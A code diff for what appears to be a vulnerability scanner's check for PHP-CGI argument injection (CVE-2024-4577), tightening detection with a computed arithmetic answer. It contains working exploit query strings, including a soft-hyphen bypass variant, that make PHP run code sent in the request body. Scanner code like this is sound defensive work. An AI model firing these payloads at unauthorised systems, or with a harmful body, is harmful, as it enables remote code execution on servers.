@@ -19,13 +19,16 @@ fn check(ex) {
             "The CGI SAPI treated -s as an option and printed the script's highlighted source instead of running it.",
             "540", "Run PHP through php-fpm (not the CGI binary), and keep the binary out of reach of the web server's URL mapping."));
     }
-    let t = kg_token();
-    let code = "<?php echo \"" + t + "\"; die(); ?>";
     for q in kg_take(["?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input", "?%ADd+allow_url_include%3d1+%ADd+auto_prepend_file%3dphp://input"]) {
+        let t = kg_token();
+        let a = kg_rand(1000, 9999);
+        let b = kg_rand(1000, 9999);
+        let answer = t + ("" + (a * b));
+        let code = "<?php echo \"" + t + "\" . (" + a + "*" + b + "); die(); ?>";
         let r = scan.probe(ex.id, "", "", #{method: "POST", path: path + q, body: code, content_type: "application/x-www-form-urlencoded"});
-        if r.body.contains(t) {
+        if r.body.contains(answer) && !base.body.contains(answer) {
             found.push(kg_req_issue("php-cgi-rce", "PHP-CGI argument injection (CVE-2024-4577)", "critical", "firm", r,
-                path + q + " → " + kg_around(r.body, t),
+                path + q + " → " + kg_around(r.body, answer),
                 "Query-string options were passed to the PHP CGI binary, which prepended the request body as PHP code and ran it.",
                 "94", "Run PHP through php-fpm, or upgrade PHP (8.3.8, 8.2.20, 8.1.29) and disable cgi.force_redirect; never let the CGI binary parse the query string."));
             break;
